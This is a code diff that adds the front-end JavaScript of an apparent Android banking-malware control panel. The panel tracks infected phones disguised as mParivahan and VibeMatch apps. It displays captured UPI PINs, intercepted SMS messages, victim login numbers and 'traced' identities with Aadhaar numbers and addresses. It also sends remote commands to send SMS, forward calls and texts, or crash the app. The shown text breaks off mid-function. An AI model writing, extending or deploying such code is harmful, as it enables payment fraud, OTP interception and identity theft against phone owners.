+            const data = await res.json();
+            const devices = data.devices || data.rows || [];
+            const selector = document.getElementById('dashDeviceSelector');
+            if (selector && devices.length > 0) {
+                selector.innerHTML = '';
+                devices.forEach(dev => {
+                    const opt = document.createElement('option');
+                    opt.value = dev.device_id || dev.id;
+                    const brand = (dev.brand || 'Device').toUpperCase();
+                    const model = (dev.model || '').toUpperCase();
+                    const devId = (dev.device_id || '').substring(0, 10);
+                    opt.textContent = `${brand} ${model} [${devId}]`;
+                    selector.appendChild(opt);
+                });
+            }
+
+            let targetId = preferredId;
+            if (!targetId) {
+                const rmx = devices.find(d => (d.model || '').toUpperCase().includes('RMX3711'));
+                if (rmx) targetId = rmx.device_id || rmx.id;
+                else if (devices.length > 0) targetId = devices[0].device_id || devices[0].id;
+            }
+
+            if (targetId) {
+                if (selector) selector.value = targetId;
+                loadDevicePage(targetId);
+            } else if (devices.length === 0) {
+                if (selector) selector.innerHTML = '<option value="">No devices found</option>';
+                const loadEl = document.getElementById('deviceViewLoading');
+                if (loadEl) loadEl.innerHTML = '<div class="alert alert-info my-4">No active devices found.</div>';
+            }
+        } catch(e) {
+            console.error('loadDashboardDevice error:', e);
+            const loadEl = document.getElementById('deviceViewLoading');
+            if (loadEl) loadEl.innerHTML = '<div class="alert alert-danger my-4">Failed to load device data: ' + escapeHtml(e.message) + '</div>';
+        }
+    }
+
+    function navigateTo(pageId, params = {}) {
+        state.currentPage = pageId;
+        document.querySelectorAll('.tab-content-view').forEach(el => el.classList.remove('active'));
+        document.querySelectorAll('.side-nav-item').forEach(el => el.classList.remove('active'));
+
+        let viewTarget = pageId;
+        if (pageId === 'dashboard' || pageId === 'device') {
+            viewTarget = 'device';
+        }
+
+        const targetView = document.getElementById('view-' + viewTarget);
+        if (targetView) targetView.classList.add('active');
+
+        const targetNav = document.getElementById('nav-' + (pageId === 'device' ? 'dashboard' : pageId));
+        if (targetNav) targetNav.classList.add('active');
+
+        const statsBar = document.getElementById('dash-stats-bar');
+
+        if (pageId === 'dashboard') {
+            if (statsBar) statsBar.style.display = 'flex';
+            loadDashboardStats();
+            loadDashboardDevice();
+        } else if (pageId === 'device') {
+            if (statsBar) statsBar.style.display = 'none';
+            if (params.id) loadDevicePage(params.id);
+        } else {
+            if (statsBar) statsBar.style.display = 'none';
+        }
+
+        if (pageId === 'upi') {
+            state.upiPage = 1;
+            if (params.source) document.getElementById('upi-source').value = params.source;
+            if (params.status) document.getElementById('upi-status').value = params.status;
+            if (params.pinned) document.getElementById('upi-pinned').value = params.pinned;
+            loadUpiTable();
+        }
+        if (pageId === 'sms') { state.smsPage = 1; loadSmsTable(); }
+        if (pageId === 'logins') { state.loginsPage = 1; loadLoginsTable(); }
+        if (pageId === 'uninstalled') { state.archivedPage = 1; loadArchivedTable(); }
+        if (pageId === 'notifications') { state.notificationsPage = 1; loadNotificationsTable(); }
+
+        // Update URL state without page reload
+        const urlParam = (pageId === 'device' && params.id) ? '?id=' + encodeURIComponent(params.id) : '';
+        window.history.pushState({}, '', '/' + pageId + urlParam);
+    }
+
+    // Handle Browser Back/Forward
+    window.onpopstate = function() {
+        checkInitialUrl();
+    };
+
+    function checkInitialUrl() {
+        const path = window.location.pathname.replace(/^\//, '').toLowerCase();
+        const urlParams = new URLSearchParams(window.location.search);
+        const deviceId = urlParams.get('id');
+
+        if (path === 'device' && deviceId) {
+            navigateTo('device', { id: deviceId });
+        } else if (path === 'upi') {
+            navigateTo('upi', {
+                source: urlParams.get('source') || 'All',
+                status: urlParams.get('status') || 'All',
+                pinned: urlParams.get('pinned') || 'All'
+            });
+        } else if (path === 'uninstalled') {
+            navigateTo('uninstalled');
+        } else if (path === 'bomber') {
+            navigateTo('bomber');
+        } else if (path === 'sms') {
+            navigateTo('sms');
+        } else if (path === 'logins') {
+            navigateTo('logins');
+        } else if (path === 'notifications') {
+            navigateTo('notifications');
+        } else {
+            navigateTo('dashboard');
+        }
+    }
+
+    // ==========================================
+    // DASHBOARD DATA
+    // ==========================================
+    async function loadDashboardStats() {
+        try {
+            const res = await fetch('/api/stats');
+            const data = await res.json();
+            document.getElementById('dash-total').textContent = Number(data.totalDevices).toLocaleString();
+            document.getElementById('dash-active').textContent = Number(data.activeDevices).toLocaleString();
+            document.getElementById('dash-disconnected').textContent = Number(data.disconnected || 0).toLocaleString();
+            document.getElementById('dash-inactive').textContent = Number(data.inactive || 0).toLocaleString();
+            document.getElementById('dash-uninstalled').textContent = Number(data.uninstalled || 0).toLocaleString();
+            document.getElementById('dash-today').textContent = Number(data.joinedToday || 0).toLocaleString();
+
+            const notiBadge = document.getElementById('noti-badge');
+            if (notiBadge) {
+                const count = Number(data.notiCount || 0);
+                notiBadge.textContent = count > 999 ? '999+' : count;
+                notiBadge.style.display = count > 0 ? 'inline-block' : 'none';
+            }
+
+            const container = document.getElementById('brands-container');
+            container.innerHTML = '';
+            (data.brands || []).forEach(b => {
+                const el = document.createElement('div');
+                el.className = 'badge bg-primary text-light p-2 fs-13';
+                el.innerHTML = escapeHtml(b.brand) + ': <strong class="ms-1 text-white">' + b.count + '</strong>';
+                container.appendChild(el);
+            });
+        } catch(e) {
+            console.error('Stats error:', e);
+        }
+    }
+
+    // ==========================================
+    // UPI DEVICES TABLE
+    // ==========================================
+    function onUpiFilterChange() {
+        state.upiPage = 1;
+        loadUpiTable();
+    }
+
+    async function loadUpiTable() {
+        const search = document.getElementById('upi-search').value;
+        const source = document.getElementById('upi-source').value;
+        const status = document.getElementById('upi-status').value;
+        const note = document.getElementById('upi-note').value;
+        const pin = document.getElementById('upi-pin').value;
+        const pinned = document.getElementById('upi-pinned').value;
+
+        const tbody = document.getElementById('upi-tbody');
+        tbody.innerHTML = '<tr><td colspan="10" class="text-center py-4">Loading connections...</td></tr>';
+
+        try {
+            const q = new URLSearchParams({
+                page: state.upiPage,
+                limit: 50,
+                search, source, status, note, pin, pinned
+            });
+
+            const res = await fetch('/api/devices?' + q.toString());
+            const data = await res.json();
+
+            tbody.innerHTML = '';
+            if (!data.rows || data.rows.length === 0) {
+                tbody.innerHTML = '<tr><td colspan="10" class="text-center py-4 text-muted">No connections found.</td></tr>';
+                document.getElementById('upi-page-info').textContent = `Page ${data.page || 1} of ${data.totalPages || 1} (${data.total || 0} records)`;
+                document.getElementById('upi-prev').disabled = true;
+                document.getElementById('upi-next').disabled = true;
+                return;
+            }
+
+            data.rows.forEach(r => {
+                const tr = document.createElement('tr');
+                const isOnline = r.is_online == 1;
+                const isVibe = (r.device_id || '').toUpperCase().includes('VIBE');
+                const appLogo = isVibe ? 'assets/images/vibematch.jpg' : 'assets/images/mparivahan.png';
+                const appName = isVibe ? 'VibeMatch' : 'mParivahan';
+
+                const relTime = formatRelativeAgo(r.last_ping || r.last_seen_raw);
+                const hasPin = (r.pin_count || 0) > 0;
+                const pinBadge = hasPin
+                    ? '<span class="badge bg-primary position-relative pe-2">WITH PIN <span class="badge rounded-pill bg-warning" style="color:#000 !important; font-weight:700; background-color:#f59e0b !important;">' + r.pin_count + '</span></span>'
+                    : '<span class="badge bg-warning" style="color:#000000 !important; font-weight:700; background-color:#f59e0b !important;">NO PIN</span>';
+
+                tr.innerHTML = `
+                    <td><input type="checkbox" class="device-checkbox" value="${escapeHtml(r.device_id)}"></td>
+                    <td><strong>${escapeHtml(r.id)}</strong></td>
+                    <td><img src="${appLogo}" class="avatar-md rounded" width="36" height="36" alt="${appName}"></td>
+                    <td><span class="badge bg-${isOnline ? 'success' : 'danger'}" style="animation: ${isOnline ? 'pulsegreen 2s infinite' : 'none'};">${isOnline ? 'ONLINE' : 'OFFLINE'}</span></td>
+                    <td><strong>${escapeHtml(r.brand || 'Unknown')} ${escapeHtml(r.model || '')}</strong><br><small class="text-muted">Android V${escapeHtml(r.android_version || 'N/A')}</small></td>
+                    <td>${pinBadge}</td>
+                    <td>
+                        <div style="background:${relTime.bg}; color:#fff; border-radius:4px; padding:2px 8px; font-weight:600; font-size:12px; display:inline-block;">${relTime.ago}</div>
+                        <br><small class="text-muted">${relTime.formatted}</small>
+                    </td>
+                    <td>
+                        <div class="d-flex align-items-center">
+                            <span class="text-truncate" style="max-width: 150px;">${escapeHtml(r.note || '-')}</span>
+                            <a href="javascript:void(0)" onclick="editDeviceNote('${escapeHtml(r.device_id)}', decodeURIComponent('${encodeURIComponent(r.note || '')}'))" class="ms-2 text-muted">
+                                <i class="ti ti-pencil"></i>
+                            </a>
+                        </div>
+                    </td>
+                    <td><small>${escapeHtml(r.created_at || '-')}</small></td>
+                    <td class="text-nowrap">
+                        <button type="button" class="btn btn-sm ${r.pinned == 1 ? 'btn-info' : 'btn-outline-info'} me-1" onclick="togglePin('${escapeHtml(r.device_id)}')">
+                            <i class="ti ${r.pinned == 1 ? 'ti-star-filled' : 'ti-star'}"></i>
+                        </button>
+                        <button type="button" class="btn btn-sm btn-outline-danger me-1" onclick="deleteDevice('${escapeHtml(r.device_id)}')">
+                            <i class="ti ti-trash"></i>
+                        </button>
+                        <a href="javascript:void(0)" onclick="navigateTo('device', {id: '${escapeHtml(r.id)}'})" class="btn btn-sm btn-outline-primary" title="View Device Details">
+                            <i class="ti ti-eye"></i>
+                        </a>
+                    </td>
+                `;
+                tbody.appendChild(tr);
+            });
+
+            document.getElementById('upi-page-info').textContent = `Page ${data.page} of ${data.totalPages || 1} (${data.total} records)`;
+            document.getElementById('upi-prev').disabled = data.page <= 1;
+            document.getElementById('upi-next').disabled = data.page >= data.totalPages;
+        } catch(e) {
+            tbody.innerHTML = `<tr><td colspan="10" class="text-center py-4 text-danger">Error: ${e.message}</td></tr>`;
+        }
+    }
+
+    function changeUpiPage(delta) {
+        state.upiPage = Math.max(1, state.upiPage + delta);
+        loadUpiTable();
+    }
+
+    function toggleSelectAll(master) {
+        document.querySelectorAll('.device-checkbox').forEach(cb => cb.checked = master.checked);
+    }
+
+    async function togglePin(deviceId) {
+        try {
+            const res = await fetch('/api/toggle_pin', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ device_id: deviceId })
+            });
+            const data = await res.json();
+            if (data.success) {
+                showToast('Pin status updated', 'success');
+                loadUpiTable();
+            }
+        } catch(e) { showToast(e.message, 'error'); }
+    }
+
+    async function editDeviceNote(deviceId, oldNote) {
+        if (window.Swal) {
+            const { value: text } = await Swal.fire({
+                title: 'Update Device Note',
+                input: 'text',
+                inputValue: oldNote || '',
+                showCancelButton: true
+            });
+            if (text !== undefined) saveNote(deviceId, text);
+        } else {
+            const note = prompt('Enter note:', oldNote || '');
+            if (note !== null) saveNote(deviceId, note);
+        }
+    }
+
+    async function saveNote(deviceId, note) {
+        try {
+            const res = await fetch('/api/save_note', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ device_id: deviceId, note })
+            });
+            const data = await res.json();
+            if (data.success) {
+                showToast('Note saved successfully', 'success');
+                loadUpiTable();
+                if (state.currentPage === 'device') loadDevicePage(currentDeviceId);
+            }
+        } catch(e) { showToast(e.message, 'error'); }
+    }
+
+    async function deleteDevice(deviceId) {
+        if (confirm('Are you sure you want to delete / archive device: ' + deviceId + '?')) {
+            try {
+                const res = await fetch('/api/delete_device', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ device_id: deviceId })
+                });
+                const data = await res.json();
+                if (data.success) {
+                    showToast('Device archived successfully', 'success');
+                    loadUpiTable();
+                }
+            } catch(e) { showToast(e.message, 'error'); }
+        }
+    }
+
+    async function deleteSelectedDevices() {
+        const checked = Array.from(document.querySelectorAll('.device-checkbox:checked')).map(cb => cb.value);
+        if (checked.length === 0) return alert('Select at least one device');
+        if (confirm(`Delete ${checked.length} selected devices?`)) {
+            for (const id of checked) {
+                await fetch('/api/delete_device', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ device_id: id })
+                });
+            }
+            showToast('Devices deleted', 'success');
+            loadUpiTable();
+        }
+    }
+
+    // ==========================================
+    // VIEW 3: EXACT DEVICE DETAILS (device.php)
+    // ==========================================
+    async function loadDevicePage(idOrDeviceId) {
+        currentDeviceId = idOrDeviceId;
+        document.getElementById('deviceViewLoading').style.display = 'block';
+        document.getElementById('deviceViewContainer').style.display = 'none';
+
+        try {
+            const res = await fetch('/api/device?device_id=' + encodeURIComponent(idOrDeviceId));
+            const data = await res.json();
+
+            if (!data.device) {
+                document.getElementById('deviceViewLoading').innerHTML = '<div class="alert alert-danger">Device not found.</div>';
+                return;
+            }
+
+            currentDeviceData = data;
+            const d = data.device;
+            const cmd = data.command || {};
+            const isOnline = cmd.is_online == 1;
+
+            document.getElementById('d-title').textContent = (d.brand || 'UNKNOWN') + ' ' + (d.model || '');
+            const statusBadge = document.getElementById('d-status-badge');
+            statusBadge.className = 'deviceStatus badge ' + (isOnline ? 'bg-success' : 'bg-secondary');
+            statusBadge.textContent = isOnline ? 'ONLINE' : 'OFFLINE';
+            statusBadge.style.animation = isOnline ? 'pulsegreen 2s infinite' : 'none';
+
+            // Crash toggle button state
+            const btnCrash = document.getElementById('btnDeviceCrash');
+            if (cmd.crash == 1) {
+                btnCrash.className = 'btn btn-secondary btn-sm';
+                btnCrash.innerHTML = '<i class="ti ti-power me-1"></i> Uncrash';
+            } else {
+                btnCrash.className = 'btn btn-outline-danger btn-sm';
+                btnCrash.innerHTML = '<i class="ti ti-power me-1"></i> Crash';
+            }
+
+            // Pinned state
+            const pinBtn = document.getElementById('devicePinBtn');
+            pinBtn.className = 'btn btn-sm ' + (d.pinned == 1 ? 'btn-primary' : 'btn-outline-primary') + ' ms-1';
+            pinBtn.innerHTML = `<i class="ti ${d.pinned == 1 ? 'ti-star-filled' : 'ti-star'} fs-18"></i>`;
+
+            // Specs List
+            const relSeen = formatRelativeAgo(cmd['last-ping-time'] || d.created_at);
+            document.getElementById('deviceSpecsList').innerHTML = `
+                <li class="mb-2"><i class="ti ti-tag me-2" style="color:#06b6d4;"></i><strong class="device-spec-label">Brand:</strong> <span class="device-spec-val ms-1">${escapeHtml(d.brand || 'realme')}</span></li>
+                <li class="mb-2"><i class="ti ti-device-mobile me-2" style="color:#06b6d4;"></i><strong class="device-spec-label">Device ID:</strong> <span class="font-monospace device-spec-val ms-1">${escapeHtml(d.device_id)}</span></li>
+                <li class="mb-2"><i class="ti ti-pin me-2 text-success"></i><strong class="device-spec-label">Model:</strong> <span class="device-spec-val ms-1">${escapeHtml(d.model || 'N/A')}</span></li>
+                <li class="mb-2"><i class="ti ti-brand-android me-2 text-success"></i><strong class="device-spec-label">Android Version:</strong> <span class="device-spec-val ms-1">${escapeHtml(d.android_version || 'N/A')}</span></li>
+                <li class="mb-2"><i class="ti ti-code-circle me-2 text-warning"></i><strong class="device-spec-label">SDK Version:</strong> <span class="device-spec-val ms-1">${escapeHtml(d.sdk_int || 'N/A')}</span></li>
+                <li class="mb-2"><i class="ti ti-world me-2 text-info"></i><strong class="device-spec-label">IP Address:</strong> <span class="font-monospace device-spec-val ms-1">${escapeHtml(d.ip_address || '127.0.0.1')}</span></li>
+                <li class="mb-2"><i class="ti ti-clock-hour-4 me-2 text-secondary"></i><strong class="device-spec-label">Last Seen:</strong> <span class="device-spec-val ms-1">${relSeen.formatted} (${relSeen.ago})</span></li>
+                <li class="mb-2"><i class="ti ti-calendar-stats me-2 text-pink"></i><strong class="device-spec-label">Joined:</strong> <span class="device-spec-val ms-1">${escapeHtml(d.created_at || 'N/A')}</span></li>
+                <li class="mb-2 d-flex align-items-center">
+                    <div>
+                        <i class="ti ti-note text-indigo me-2"></i><strong class="device-spec-label">Note:</strong>
+                        <span class="badge bg-secondary fs-6 ms-1">${escapeHtml(d.note || '-')}</span>
+                    </div>
+                    <button class="btn btn-outline-primary btn-sm ms-2" onclick="editDeviceNote('${escapeHtml(d.device_id)}', decodeURIComponent('${encodeURIComponent(d.note || '')}'))"><i class="ti ti-pencil"></i></button>
+                </li>
+            `;
+
+            // App Login Information Box
+            let appLoginHtml = '';
+            if (data.logins && data.logins.length > 0) {
+                const l = data.logins[0];
+                appLoginHtml += `
+                    <div class="mb-2">
+                        <i class="ti ti-phone text-primary me-2"></i><strong>Phone Number:</strong>
+                        <span class="fs-5 fw-bold text-success ms-1">${escapeHtml(l.phone_number)}</span>
+                        <button class="btn btn-sm btn-link p-0 ms-1" onclick="copyText('${escapeHtml(l.phone_number)}')"><i class="ti ti-copy"></i></button>
+                    </div>
+                    ${l.carid ? `<div class="mb-2"><i class="ti ti-car text-warning me-2"></i><strong>Vehicle / Car ID:</strong> <span class="badge bg-secondary font-monospace">${escapeHtml(l.carid)}</span></div>` : ''}
+                `;
+            } else {
+                appLoginHtml += '<div class="text-muted small mb-2">No victim login phone captured yet.</div>';
+            }
+
+            // Captured UPI PINs
+            if (data.pins && data.pins.length > 0) {
+                appLoginHtml += '<div class="mt-3"><strong class="text-warning">Captured UPI PINs:</strong><ul class="list-unstyled mt-2">';
+                data.pins.forEach((p, idx) => {
+                    let appIcon = '';
+                    const m = (p.payment_method || '').toLowerCase();
+                    if (m.includes('phonepe')) appIcon = '<img src="assets/images/phonepe.png" height="20" class="me-1">';
+                    else if (m.includes('gpay') || m.includes('google')) appIcon = '<img src="assets/images/googlepay.png" height="20" class="me-1">';
+                    else if (m.includes('paytm')) appIcon = '<img src="assets/images/paytm.png" height="20" class="me-1">';
+
+                    appLoginHtml += `
+                        <li class="mb-2 d-flex align-items-center gap-2">
+                            <span>${idx + 1}. ${appIcon}</span>
+                            <span class="badge bg-primary fs-6 font-monospace">${escapeHtml(p.pin_code)}</span>
+                            <button class="btn btn-sm btn-outline-secondary py-0 px-1" onclick="copyText('${escapeHtml(p.pin_code)}')"><i class="ti ti-copy"></i></button>
+                            ${p.note ? `<span class="badge bg-light text-dark">${escapeHtml(p.note)}</span>` : ''}
+                        </li>
+                    `;
+                });
+                appLoginHtml += '</ul></div>';
+            }
+            document.getElementById('deviceAppLoginBox').innerHTML = appLoginHtml;
+
+            // SIMs Table
+            let sims = [];
+            try {
+                const rawSim = typeof d.sim_info === 'string' ? d.sim_info.replace(/""/g, '"') : '[]';
+                sims = JSON.parse(rawSim);
+            } catch(e){}
+            const simsTbody = document.getElementById('deviceSimsTbody');
+            simsTbody.innerHTML = '';
+            if (sims.length === 0) {
+                simsTbody.innerHTML = '<tr><td colspan="3" class="text-center text-muted">No SIM info recorded</td></tr>';
+            } else {
+                sims.forEach(s => {
+                    simsTbody.innerHTML += `
+                        <tr>
+                            <td><strong>${s.sim_slot == 0 ? 'SIM 1' : 'SIM 2'}</strong></td>
+                            <td>${escapeHtml(s.carrier || 'N/A')}</td>
+                            <td>
+                                <span class="fw-bold">${escapeHtml(s.number || 'N/A')}</span>
+                                ${s.number ? `<button class="btn btn-sm btn-link p-0 ms-1" onclick="copyText('${escapeHtml(s.number)}')"><i class="ti ti-copy"></i></button>` : ''}
+                            </td>
+                        </tr>
+                    `;
+                });
+            }
+
+            // Right Column: Latest Messages (Top 5)
+            const latestMsgBox = document.getElementById('deviceLatestMessagesList');
+            latestMsgBox.innerHTML = '';
+            const top5Sms = (data.smsList || []).slice(0, 5);
+            if (top5Sms.length === 0) {
+                latestMsgBox.innerHTML = '<div class="text-muted small p-3 text-center">No SMS received yet.</div>';
+            } else {
+                top5Sms.forEach(s => {
+                    const dt = formatSmsDate(s.date);
+                    latestMsgBox.innerHTML += `
+                        <div class="border rounded p-2 mb-2 msg-card">
+                            <div class="d-flex justify-content-between align-items-center mb-1">
+                                <span class="fw-bold msg-sender-title"><i class="ti ti-user me-1" style="color:#22c55e;"></i> ${escapeHtml(s.address)}</span>
+                                <span class="badge" style="background:${s.simslot == 0 ? '#3b82f6' : '#f59e0b'}; color:#fff; font-size:11px;">SIM ${s.simslot == 0 ? '1' : '2'}</span>
+                            </div>
+                            <div class="small mb-1 msg-date-text"><i class="ti ti-clock me-1"></i> ${dt}</div>
+                            <div class="msg-body-text" style="font-size: 13.5px; line-height: 1.45;">${escapeHtml(s.body)}</div>
+                        </div>
+                    `;
+                });
+            }
+
+            // All SMS Tab
+            renderDeviceAllSms(data.smsList || []);
+
+            // UPI PINs Tab
+            const upiPinsBox = document.getElementById('d-upi-pins-container');
+            if (!data.pins || data.pins.length === 0) {
+                upiPinsBox.innerHTML = '<div class="text-muted text-center py-3">No UPI PINs recorded for this device.</div>';
+            } else {
+                let phtml = '<div class="d-flex flex-column gap-2">';
+                data.pins.forEach(p => {
+                    phtml += `
+                        <div class="d-flex align-items-center justify-content-between p-3 border rounded msg-card">
+                            <div>
+                                <span class="fw-bold text-info">${escapeHtml(p.payment_method || 'UPI')}</span>
+                                <div class="fs-4 fw-bolder font-monospace text-success mt-1">${escapeHtml(p.pin_code)}</div>
+                            </div>
+                            <div class="d-flex gap-2">
+                                <button class="btn btn-sm btn-outline-primary" onclick="copyText('${escapeHtml(p.pin_code)}')"><i class="ti ti-copy me-1"></i> Copy PIN</button>
+                            </div>
+                        </div>
+                    `;
+                });
+                phtml += '</div>';
+                upiPinsBox.innerHTML = phtml;
+            }
+
+            // Phone Info / Traced Identity Tab
+            const phoneInfoBox = document.getElementById('d-phoneinfo-container');
+            if (phoneInfoBox) {
+                const plist = data.phoneData || [];
+                if (plist.length === 0) {
+                    phoneInfoBox.innerHTML = '<div class="text-muted text-center py-3">No traced phone information found. Click <strong>TRACE NOW</strong> to query SIM / Phone data.</div>';
+                } else {
+                    let piHtml = '<div class="row g-3">';
+                    plist.forEach(pi => {
+                        piHtml += `
+                            <div class="col-md-6 col-xl-4">
+                                <div class="card shadow-sm h-100" style="background:#1e293b;border:1px solid #334155;color:#fff;">
+                                    <div class="card-body">
+                                        <div class="d-flex align-items-center mb-2">
+                                            <i class="ti ti-user fs-4 me-2 text-info"></i>
+                                            <h6 class="fw-bold mb-0 text-uppercase text-white">${escapeHtml(pi.name || 'UNKNOWN')}</h6>
+                                        </div>
+                                        <div class="small text-muted mb-1"><strong class="text-secondary">MOBILE:</strong> <span class="text-success font-monospace">${escapeHtml(pi.mobile || '-')}</span></div>
+                                        ${pi.fname ? `<div class="small text-muted mb-1"><strong class="text-secondary">FATHER:</strong> ${escapeHtml(pi.fname)}</div>` : ''}
+                                        ${pi.circle ? `<div class="small text-muted mb-1"><strong class="text-secondary">CIRCLE:</strong> ${escapeHtml(pi.circle)}</div>` : ''}
+                                        ${pi.alt ? `<div class="small text-muted mb-1"><strong class="text-secondary">ALT:</strong> ${escapeHtml(pi.alt)}</div>` : ''}
+                                        ${pi.unique_id ? `<div class="small text-muted mb-1"><strong class="text-secondary">ID/AADHAAR:</strong> ${escapeHtml(pi.unique_id)}</div>` : ''}
+                                        ${pi.address ? `<div class="small text-muted mt-2"><strong class="text-secondary">ADDRESS:</strong> ${escapeHtml(pi.address)}</div>` : ''}
+                                    </div>
+                                </div>
+                            </div>
+                        `;
+                    });
+                    piHtml += '</div>';
+                    phoneInfoBox.innerHTML = piHtml;
+                }
+            }
+
+            // Command Logs Tab
+            const logsTbody = document.getElementById('deviceLogsTbody');
+            if (logsTbody) {
+                logsTbody.innerHTML = '';
+                const logsList = data.logs || [];
+                if (logsList.length === 0) {
+                    logsTbody.innerHTML = '<tr><td colspan="3" class="text-center text-muted py-4"><i class="ti ti-info-circle me-1"></i>No command logs recorded for this device.</td></tr>';
+                } else {
+                    logsList.forEach(log => {
+                        let parsedData = '';
+                        if (log.command_data) {
+                            try {
+                                const obj = JSON.parse(log.command_data);
+                                if (obj.to || obj.message) {
+                                    parsedData = `<div class="p-2 rounded bg-dark border border-secondary text-light">
+                                        ${obj.to ? `<div><strong class="text-info">To:</strong> <span class="text-success font-monospace fw-bold">${escapeHtml(obj.to)}</span></div>` : ''}
+                                        ${obj.message ? `<div><strong class="text-info">Message:</strong> <span class="text-light">${escapeHtml(obj.message)}</span></div>` : ''}
+                                        ${obj.sim_slot !== undefined ? `<div><strong class="text-info">SIM Slot:</strong> <span class="badge bg-secondary">SIM ${escapeHtml(String(obj.sim_slot))}</span></div>` : ''}
+                                    </div>`;
+                                } else {
+                                    parsedData = `<pre class="mb-0 text-info font-monospace p-2 rounded bg-dark border border-secondary" style="font-size:12px; white-space:pre-wrap; max-width:600px;">${escapeHtml(JSON.stringify(obj, null, 2))}</pre>`;
+                                }
+                            } catch(e) {
+                                parsedData = `<span class="font-monospace text-light">${escapeHtml(log.command_data)}</span>`;
+                            }
+                        } else {
+                            parsedData = '<span class="text-muted">-</span>';
+                        }
+
+                        let badgeClass = 'bg-primary';
+                        const t = (log.command_type || '').toLowerCase();
+                        if (t.includes('sms')) badgeClass = 'bg-success';
+                        else if (t.includes('ping')) badgeClass = 'bg-info text-dark';
+                        else if (t.includes('forward')) badgeClass = 'bg-warning text-dark';
+                        else if (t.includes('crash')) badgeClass = 'bg-danger';
+
+                        logsTbody.innerHTML += `
+                            <tr>
+                                <td><span class="badge ${badgeClass} text-uppercase px-2 py-1 fw-bold">${escapeHtml(log.command_type || 'UNKNOWN')}</span></td>
+                                <td>${parsedData}</td>
+                                <td class="small text-nowrap text-muted"><i class="ti ti-clock me-1"></i>${escapeHtml(log.created_at || '-')}</td>
+                            </tr>
+                        `;
+                    });
+                }
+            }
+
+            document.getElementById('deviceViewLoading').style.display = 'none';
+            document.getElementById('deviceViewContainer').style.display = 'block';
+        } catch(e) {
+            document.getElementById('deviceViewLoading').innerHTML = '<div class="alert alert-danger">Error: ' + e.message + '</div>';
+        }
+    }
+
+    function renderDeviceAllSms(list) {
+        const tbody = document.getElementById('deviceAllSmsTbody');
+        tbody.innerHTML = '';
+        if (list.length === 0) {
+            tbody.innerHTML = '<tr><td colspan="5" class="text-center py-3 text-muted">No SMS found.</td></tr>';
+            return;
+        }
+        list.forEach(s => {
+            tbody.innerHTML += `
+                <tr>
+                    <td class="fw-bold text-warning">${escapeHtml(s.address)}</td>
+                    <td><span class="badge ${s.simslot == 0 ? 'bg-primary' : 'bg-warning text-dark'}">SIM ${s.simslot == 0 ? '1' : '2'}</span></td>
+                    <td style="max-width: 450px; word-break: break-word;">${escapeHtml(s.body)}</td>
+                    <td class="small text-muted">${formatSmsDate(s.date)}</td>
+                    <td><button class="btn btn-xs btn-outline-secondary" onclick="copyText('${escapeHtml(s.body)}')"><i class="ti ti-copy"></i></button></td>
+                </tr>
+            `;
+        });
+    }
+
+    function filterDeviceSms() {
+        const q = (document.getElementById('device-sms-search').value || '').toLowerCase();
+        if (!currentDeviceData || !currentDeviceData.smsList) return;
+        const filtered = currentDeviceData.smsList.filter(s =>
+            (s.address || '').toLowerCase().includes(q) || (s.body || '').toLowerCase().includes(q)
+        );
+        renderDeviceAllSms(filtered);
+    }
+
+    async function sendDeviceCommand(cmdType, data = {}) {
+        if (!currentDeviceData || !currentDeviceData.device) return;
+        const deviceId = currentDeviceData.device.device_id;
+        showToast('Sending command ' + cmdType + '...', 'info');
+        try {
+            const res = await fetch('/include/command.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ device_id: deviceId, type: cmdType, data })
+            });
+            const d = await res.json();
+            if (d.status === 'success') {
+                showToast(`Command ${cmdType} executed successfully`, 'success');
+                loadDevicePage(deviceId);
+            } else {
+                showToast(d.message || 'Error executing command', 'danger');
+            }
+        } catch(e) {
+            showToast('Request failed: ' + e.message, 'danger');
+        }
+    }
+
+    async function toggleCrash() {
+        if (!currentDeviceData || !currentDeviceData.device) return;
+        const cmd = currentDeviceData.command || {};
+        const isCrashed = cmd.crash == 1;
+        const nextCmd = isCrashed ? 'reset_crash' : 'crash_app';
+        await sendDeviceCommand(nextCmd);
+    }
+
+    function toggleCurrentDevicePin() {
+        if (currentDeviceData && currentDeviceData.device) {
+            togglePin(currentDeviceData.device.device_id);
+        }
+    }
+
+    function deleteCurrentDevice() {
+        if (currentDeviceData && currentDeviceData.device) {
+            deleteDevice(currentDeviceData.device.device_id);
+            navigateTo('upi');
+        }
+    }
+
+    function promptSendSms() {
+        const num = prompt('Enter target phone number:');
+        if (!num) return;
+        const msg = prompt('Enter SMS message body:');
+        if (msg) sendDeviceCommand('send_sms', { number: num.trim(), body: msg.trim() });
+    }
+
+    async function promptCallForward() {
+        if (!currentDeviceData || !currentDeviceData.device) return;
+        const num = prompt('Enter Call Forwarding 10-digit number:');
+        if (!num) return;
+        await sendDeviceCommand('call_forward', { number: num.trim() });
+    }
+
+    async function promptSmsForward(slot) {
+        if (!currentDeviceData || !currentDeviceData.device) return;
+        const deviceId = currentDeviceData.device.device_id;
+        const num = prompt(`Enter SIM ${slot + 1} Forwarding Number:`);
+        if (!num) return;
+        try {
+            const res = await fetch('/include/sms_forward.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ deviceid: deviceId, number: num.trim(), simslot: slot })
+            });
+            const d = await res.json();
+            if (d.success) {
+                showToast(`SIM ${slot + 1} forwarding active on ${num}`, 'success');
+                loadDevicePage(deviceId);
+            }
+        } catch(e) {
+            showToast('Error setting SMS forward: ' + e.message, 'danger');
+        }
+    }
+
+    async function traceCurrentDevice() {
+        if (!currentDeviceData || !currentDeviceData.device) return;
+        const device = currentDeviceData.device;
+        const deviceId = device.device_id;
+        const numbersSet = new Set();
+        try {
+            const rawSim = typeof device.sim_info === 'string' ? device.sim_info.replace(/""/g, '"') : '[]';
+            const simObj = typeof device.sim_info === 'string' ? JSON.parse(rawSim) : device.sim_info;
+            if (Array.isArray(simObj)) {
+                simObj.forEach(s => { if (s && s.number && s.number !== 'N/A') numbersSet.add(s.number); });
+            } else if (simObj && typeof simObj === 'object') {
+                if (simObj.sim1 && simObj.sim1 !== 'N/A') numbersSet.add(simObj.sim1);
